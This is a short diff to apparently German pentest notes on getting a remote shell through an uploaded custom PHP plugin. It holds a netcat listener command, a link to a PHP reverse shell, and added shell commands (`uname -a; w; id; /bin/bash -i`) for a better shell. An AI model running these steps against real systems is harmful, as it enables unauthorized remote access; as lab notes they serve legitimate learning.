@@ -138,6 +138,9 @@ remote Shell implementation?
 costom php plugin mit remote shell uploaden
 
  `nc -v -n -l -p 1234`
+für bessere Shell
+`uname -a; w; id; /bin/bash -i
+`
 
 https://pentestmonkey.net/tools/web-shells/php-reverse-shell
 
